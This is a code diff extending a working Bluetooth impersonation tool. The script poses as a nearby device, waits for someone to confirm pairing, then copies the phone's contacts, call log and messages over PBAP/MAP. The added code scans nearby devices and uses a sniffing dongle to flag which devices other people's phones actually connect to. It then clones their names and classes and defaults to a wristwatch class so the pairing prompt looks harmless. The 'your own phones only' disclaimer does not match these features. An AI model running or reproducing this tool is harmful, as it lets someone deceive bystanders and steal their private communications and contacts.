@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-# Shows why a mistaken pairing confirmation with an unknown device is dangerous. X23 takes
+# Shows why a mistaken pairing confirmation with an unknown device is dangerous. This phone takes
 # the name of a device, waits for a phone to pair with it, and once the person confirms the
 # pairing on that phone it pulls the phone's contacts, call log and messages over the normal
 # Bluetooth profiles PBAP and MAP, then drops the bond. For your own phones only.
@@ -8,10 +8,10 @@ import dbus, dbus.service
 from dbus.mainloop.glib import DBusGMainLoop
 from gi.repository import GLib
 
-NAME = os.environ.get('X23_NAME', 'TANK M3 Ultra')  # the name X23 shows
-OWNER = os.environ.get('X23_OWNER', 'droidian')
-UID = os.environ.get('X23_UID', '')
-OUT = os.path.join(os.environ.get('X23_OUT', '/home/%s/x23-data' % OWNER), 'grab.vcf')
+NAME = os.environ.get('DKIT_NAME', 'TANK M3 Ultra')  # the name this phone shows
+OWNER = os.environ.get('DKIT_OWNER', 'droidian')
+UID = os.environ.get('DKIT_UID', '')
+OUT = os.path.join(os.environ.get('DKIT_OUT', '/home/%s/dkit-data' % OWNER), 'grab.vcf')
 log = lambda *a: print(*a, flush=True)
 
 
@@ -37,11 +37,133 @@ class Agent(dbus.service.Object):
     def Cancel(self): log('  the phone cancelled the pairing')
 
 
+def nearby(system):
+    """Scans a few seconds and returns [(address, name, class)] of the devices around, the
+    strongest first, so one can be chosen to pose as. It connects to nothing."""
+    import time
+    om = dbus.Interface(system.get_object('org.bluez', '/'), 'org.freedesktop.DBus.ObjectManager')
+    hci = dbus.Interface(system.get_object('org.bluez', '/org/bluez/hci0'), 'org.bluez.Adapter1')
+    try:
+        hci.SetDiscoveryFilter(dbus.Dictionary(
+            {'Transport': dbus.String('auto'), 'RSSI': dbus.Int16(-127)}, signature='sv'))
+    except dbus.DBusException:
+        pass
+    hci.StartDiscovery()
+    try:
+        time.sleep(8)
+    finally:
+        try: hci.StopDiscovery()
+        except dbus.DBusException: pass
+    found = []
+    for _, ifaces in om.GetManagedObjects().items():
+        d = ifaces.get('org.bluez.Device1')
+        name = str(d.get('Name') or d.get('Alias') or '') if d else ''
+        if name:
+            found.append((int(d.get('RSSI', -127)), str(d.get('Address', '')), name, int(d.get('Class', 0))))
+    return [(a, n, c) for _, a, n, c in sorted(found, key=lambda x: -x[0])][:20]
+
+
+def start_links(seconds):
+    """Starts a short nRF CONNECT_IND capture in the background if a ButteRFly dongle is plugged
+    in; returns the process or None. It runs on the other radio, beside the hci0 scan, so the two
+    cost no extra time. The dongle shows who connects to whom; hci0 cannot see that."""
+    whad = '/opt/whad/bin/python'
+    script = os.path.join(os.path.dirname(os.path.abspath(__file__)), 'nrf52840.py')
+    if not os.path.exists(whad):
+        return None
+    try:
+        up = subprocess.run(['/opt/whad/bin/whadup'], capture_output=True, text=True, timeout=10)
+        if 'uart0' not in up.stdout:
+            return None
+        log('A dongle is here too, so this also catches who connects to whom ...')
+        return subprocess.Popen([whad, script, '--links-json', 'uart0', str(seconds)],
+                                stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, text=True)
+    except (OSError, subprocess.SubprocessError):
+        return None
+
+
+def read_links(proc):
+    """The background capture's result: ({host address: [client address]}, [[address, ...]]) --
+    the hard CONNECT_IND links (who connected to whom) and the groups whose signal moved the same
+    way (a guess that they are near each other). The dongle's first start can take half a minute."""
+    if not proc:
+        return {}, []
+    import json
+    try:
+        out, _ = proc.communicate(timeout=60)
+        data = json.loads(out or '{}')
+    except (subprocess.SubprocessError, ValueError, OSError):
+        try: proc.kill()
+        except OSError: pass
+        return {}, []
+    links = {host.lower(): [c['client'].lower() for c in clients] for host, clients in data.get('links', {}).items()}
+    near = [[a.lower() for a in group] for group in data.get('near', [])]
+    return links, near
+
+
+def choose_identity(system):
+    """The name and class to pose as: a device picked from a scan, or one typed by hand. When an
+    nRF dongle is plugged in too, the list marks the devices that something actually connects to,
+    so the right one to pose as is easy to spot. The default class is a wristwatch, the one most
+    phones show a harmless pairing prompt for."""
+    def typed():
+        try:
+            answer = input('Name to show, Enter = %s: ' % NAME).strip()
+        except (EOFError, KeyboardInterrupt):
+            answer = ''
+        return answer or NAME, None
+    try:
+        if input('Scan for a device to pose as? Enter = yes, n = type a name: ').strip().lower() in ('n', 'no'):
+            return typed()
+    except (EOFError, KeyboardInterrupt):
+        return NAME, None
+    log('Scanning a few seconds ...')
+    proc = start_links(8)
+    devices = nearby(system)          # the hci0 scan, beside the dongle's capture
+    links, near = read_links(proc)    # who connects to whom, and who moves together; empty without a dongle
+    if not devices:
+        print('Nothing with a name was found nearby.')
+        return typed()
+    names = {addr.lower(): name for addr, name, _ in devices}
+    partners = {}                     # address -> the other addresses whose signal moved with it
+    for group in near:
+        for a in group:
+            partners.setdefault(a, set()).update(x for x in group if x != a)
+    # the devices something connects to first, then the ones that move together, then the rest
+    devices.sort(key=lambda d: (d[0].lower() not in links, d[0].lower() not in partners))
+    for i, (addr, name, cls) in enumerate(devices, 1):
+        a = addr.lower()
+        if links.get(a):
+            mark = '  <- connected by %s' % ', '.join(names.get(c, c) for c in links[a][:2])
+        elif a in links:
+            mark = '  <- something connects to it'
+        elif a in partners:
+            mark = '  ~ moves with %s' % ', '.join(names.get(p, p) for p in list(partners[a])[:2])
+        else:
+            mark = ''
+        print('%2d  %-24s %s  %s%s' % (i, name[:24], addr, '0x%06x' % cls if cls else '', mark))
+    while True:
+        try:
+            answer = input('Number to pose as it, a name to type one, Enter = %s: ' % NAME).strip()
+        except (EOFError, KeyboardInterrupt):
+            return NAME, None
+        if not answer:
+            return NAME, None
+        if answer.isdecimal() and 1 <= int(answer) <= len(devices):
+            _, name, cls = devices[int(answer) - 1]
+            return name, cls or None
+        if not answer.isdecimal():
+            return answer, None
+        print('There is no %s in the list.' % answer)
+
+
 def main():
     DBusGMainLoop(set_as_default=True)
     system = dbus.SystemBus()
     adapter = dbus.Interface(system.get_object('org.bluez', '/org/bluez/hci0'), 'org.freedesktop.DBus.Properties')
     hci = dbus.Interface(system.get_object('org.bluez', '/org/bluez/hci0'), 'org.bluez.Adapter1')
+    name, cls = choose_identity(system)
+    major, minor = (cls >> 8 & 0x1f, cls >> 2 & 0x3f) if cls else (7, 2)  # default: wearable / wristwatch
     was = {k: adapter.Get('org.bluez.Adapter1', k) for k in ('Alias', 'Pairable', 'Discoverable', 'DiscoverableTimeout')}
     state = {'paired': None, 'clean': False}
 
@@ -56,25 +178,25 @@ def main():
         if state['paired']: # leave no bond behind
             try: hci.RemoveDevice(state['paired'])
             except dbus.DBusException: pass
-        log('\nX23 is back to normal, no bond is left.')
+        log('\nThis phone is back to normal, no bond is left.')
 
     try:
-        # 1. become the device: its name, a wearable class, visible and pairable
-        subprocess.run(['btmgmt', 'class', '7', '2'], capture_output=True)  # wearable / wristwatch
-        adapter.Set('org.bluez.Adapter1', 'Alias', NAME)
+        # 1. become the device: its name, its class, visible and pairable
+        subprocess.run(['btmgmt', 'class', str(major), str(minor)], capture_output=True)
+        adapter.Set('org.bluez.Adapter1', 'Alias', name)
         adapter.Set('org.bluez.Adapter1', 'DiscoverableTimeout', dbus.UInt32(0))
         adapter.Set('org.bluez.Adapter1', 'Pairable', True)
         adapter.Set('org.bluez.Adapter1', 'Discoverable', True)
-        log('X23 now looks like "%s".' % NAME)
+        log('This phone now looks like "%s".' % name)
 
         # 2. a pairing agent that accepts on our side; the phone decides
-        Agent(system, '/x23/grab')
+        Agent(system, '/dkit/grab')
         mgr = dbus.Interface(system.get_object('org.bluez', '/org/bluez'), 'org.bluez.AgentManager1')
-        mgr.RegisterAgent('/x23/grab', 'DisplayYesNo')
-        mgr.RequestDefaultAgent('/x23/grab')
+        mgr.RegisterAgent('/dkit/grab', 'DisplayYesNo')
+        mgr.RequestDefaultAgent('/dkit/grab')
 
         # 3. wait for the phone to pair (the person taps "%s" in its Bluetooth list)
-        log('\nOpen Bluetooth on your phone, tap "%s" and confirm (up to 150 s) ...' % NAME)
+        log('\nOpen Bluetooth on your phone, tap "%s" and confirm (up to 150 s) ...' % name)
         loop = GLib.MainLoop()
 
         def check():
